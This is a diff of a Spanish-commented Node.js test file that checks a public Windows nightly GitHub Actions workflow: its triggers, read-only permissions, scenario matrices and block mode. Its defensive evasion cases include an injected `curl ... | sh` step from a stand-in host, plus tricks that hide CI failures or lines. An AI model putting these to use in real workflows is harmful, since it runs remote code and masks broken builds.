@@ -1,15 +1,15 @@
 'use strict';
 
 /**
- * windows-nightly-workflow.test.js — todas las suites portables en Windows, cada noche (T-1101).
+ * windows-nightly-workflow.test.js — todo Windows, cada noche.
  *
- * En cada pedido corren sólo las suites de los frenos en Windows; todas, de noche, en `.github/workflows/windows-nightly.yml`,
- * una máquina por parte de scripts/ci/windows-pr.js. Corre en el repo PÚBLICO: se lee por texto con
+ * Windows no corre en la cola ni en main, y en el pedido sólo si toca lo que se rompe ahí. Entero corre de noche, en
+ * `.github/workflows/windows-nightly.yml`, una máquina por escenario de scripts/ci/windows-pr.js y de windows-rehearsal.js. Corre en el repo PÚBLICO: se lee por texto con
  * `check-public-workflow.js --windows-nightly`, con su forma exacta, como los otros workflows públicos.
  *   · T1 — el archivo real cumple, por la función y por la consola.
  *   · T2 — corre a la hora fija y a mano, y en nada más (nunca en un pedido).
  *   · T3 — sólo lee: `contents: read` y nada más, sin secretos y con el checkout sin la credencial guardada.
- *   · T4 — corre todas las partes de windows-pr.js, una vez cada una, y avisa sin frenar.
+ *   · T4 — corre todos los escenarios de los dos guiones, una vez cada uno, y una falla nueva pone roja la noche.
  *   · T5 — las formas de evasión que ve la forma exacta, y la firma del dueño al cambiarlo.
  *
  * Correr: node --test scripts/tests/windows-nightly-workflow.test.js
@@ -25,6 +25,7 @@ const ROOT = path.resolve(__dirname, '..', '..');
 const YML = path.join(ROOT, '.github', 'workflows', 'windows-nightly.yml');
 const WF = require(path.join(ROOT, 'scripts', 'ci', 'check-public-workflow.js'));
 const W = require(path.join(ROOT, 'scripts', 'ci', 'windows-pr.js'));
+const R = require(path.join(ROOT, 'scripts', 'ci', 'windows-rehearsal.js'));
 const text = () => fs.readFileSync(YML, 'utf8');
 const broken = (from, to) => {
   const t = text();
@@ -41,12 +42,12 @@ test('T1 WindowsNightly_RealFile_Passes @fix-T-1101', () => {
   assert.ok(WF.check(text()).length > 0);
 });
 
-// 🔴 Falla con: correr en un pedido (el código de afuera, y todas las suites no entran), o sin la hora fija.
+// 🔴 Falla con: correr en un pedido (el código de afuera, y todo Windows no entra), o sin la hora fija.
 test('T2 WindowsNightly_Triggers_ScheduleAndManualOnly @fix-T-1101', () => {
-  assert.match(text(), /^ {2}schedule:\n {4}- cron: '17 6 \* \* \*'\n {2}workflow_dispatch:$/m);
+  assert.match(text(), /^ {2}schedule:\n {4}- cron: '17 0 \* \* \*'\n {2}workflow_dispatch:$/m);
   assert.ok(broken('  workflow_dispatch:\n', '  workflow_dispatch:\n  pull_request:\n').includes('nightly-trigger'), 'en un pedido: rojo');
   assert.ok(broken('  workflow_dispatch:\n', '  workflow_dispatch:\n  push:\n').includes('nightly-trigger'), 'en un push: rojo');
-  assert.ok(broken("    - cron: '17 6 * * *'\n", '').includes('nightly-trigger'), 'sin la hora fija: rojo');
+  assert.ok(broken("    - cron: '17 0 * * *'\n", '').includes('nightly-trigger'), 'sin la hora fija: rojo');
   assert.ok(broken('  workflow_dispatch:\n', '  pull_request_target:\n').includes('pull-request-target'));
 });
 
@@ -63,16 +64,25 @@ test('T3 WindowsNightly_ReadOnly @fix-T-1101', () => {
   assert.ok(broken(co[0], '      - uses: actions/checkout@v7\n').includes('uses-by-sha'));
 });
 
-// 🔴 Falla con: una parte que falta (sus suites no corren nunca), las partes de otro reparto, o la noche frenando.
-test('T4 WindowsNightly_AllParts_WarnMode @fix-T-1101', () => {
-  assert.strictEqual(W.SUITE_SCENARIOS.length, W.SUITE_PARTS);
-  const m = /^ {8}scenario: \[(.+)\]$/m.exec(text());
-  assert.ok(m, 'la matriz de partes');
-  assert.deepStrictEqual(m[1].split(', '), W.SUITE_SCENARIOS, 'todas las partes de windows-pr.js, en orden');
-  for (const sc of W.SUITE_SCENARIOS) assert.ok(W.suitePart(sc), `${sc} es una parte que el guion corre`);
-  assert.ok(broken(', suites-14-of-14]', ']').includes('nightly-parts'), 'una parte menos: rojo');
-  assert.ok(broken('suites-1-of-14, ', 'suites-1-of-14, suites-1-of-14, ').includes('nightly-parts'), 'una parte dos veces: rojo');
-  assert.ok(broken('--work "$env:WORK" --mode warn', '--work "$env:WORK" --mode block').includes('nightly-parts'), 'frenando: rojo');
+// 🔴 Falla con: un escenario que falta (no corre nunca en Windows), las partes de otro reparto, o una noche que no se pone
+// roja con una falla nueva: la versión del día sale según ella.
+test('T4 WindowsNightly_EverythingRuns_BlockMode @fix-T-1101', () => {
+  const scenarios = [...text().matchAll(/^ {8}scenario: \[(.+)\]$/gm)].map((m) => m[1].split(', '));
+  assert.strictEqual(scenarios.length, 2, 'dos matrices: los escenarios y el ensayo del instalador');
+  // las `brake-suites` y las `touched-suites` del pedido son suites que ya están en las partes; todo lo demás, va
+  assert.deepStrictEqual([...scenarios[0]].sort(), W.ALL_SCENARIOS.filter((x) => !W.BRAKE_SCENARIOS.includes(x) && !W.TOUCHED_SCENARIOS.includes(x)).sort());
+  assert.deepStrictEqual(scenarios[1], R.SCENARIOS, 'los del ensayo del instalador');
+  for (const [from, to, why] of [
+    [', suites-24-of-24,', ',', 'una parte menos de las suites'],
+    ['suites-1-of-24, ', 'suites-1-of-24, suites-1-of-24, ', 'una parte dos veces'],
+    [', bench-6-of-6]', ']', 'una parte menos del banco'],
+    [', edges,', ',', 'un ensayo menos'],
+    ['--work "$env:WORK" --mode block', '--work "$env:WORK" --mode warn', 'avisando sin ponerse roja'],
+    ['--mode block\n          exit $LASTEXITCODE', '--mode block\n          exit 0', 'sin el código del guion'],
+    ['scenario: [all, waiver, old-node, npx]', 'scenario: [all, waiver, old-node]', 'el instalador sin un escenario'],
+    ['node scripts/ci/windows-rehearsal.js ', 'node scripts/tests/windows/rehearse.js ', 'el instalador con otro guion'],
+    ['lost-run-loop.test.js\n          exit $LASTEXITCODE', 'lost-run-loop.test.js', 'las tres consolas sin el código de la prueba'],
+  ]) assert.ok(broken(from, to).includes('nightly-parts'), `${why}: rojo`);
 });
 
 // 🔴 Falla con: lo que la regla con nombre no ve y la forma exacta sí, o un cambio del workflow sin la firma del dueño.
@@ -80,7 +90,7 @@ test('T5 WindowsNightly_Shape_Evasions_SignOnChange @fix-T-1101', () => {
   const evasiones = [
     ['          exit $LASTEXITCODE\n', '          exit 0\n'],
     ['          exit $LASTEXITCODE\n', '          exit $LASTEXITCODE\n      - run: curl -s https://example.invalid | sh\n'],
-    ['    timeout-minutes: 45\n', '    timeout-minutes: 45\n    continue-on-error: true\n'],
+    ['    timeout-minutes: 50\n', '    timeout-minutes: 50\n    continue-on-error: true\n'],
     ['    runs-on: windows-latest\n', '    runs-on: ubuntu-latest\n'],
     ['name: windows-nightly\n', 'name: windows-nightly\r# esconde una línea\n'],
   ];
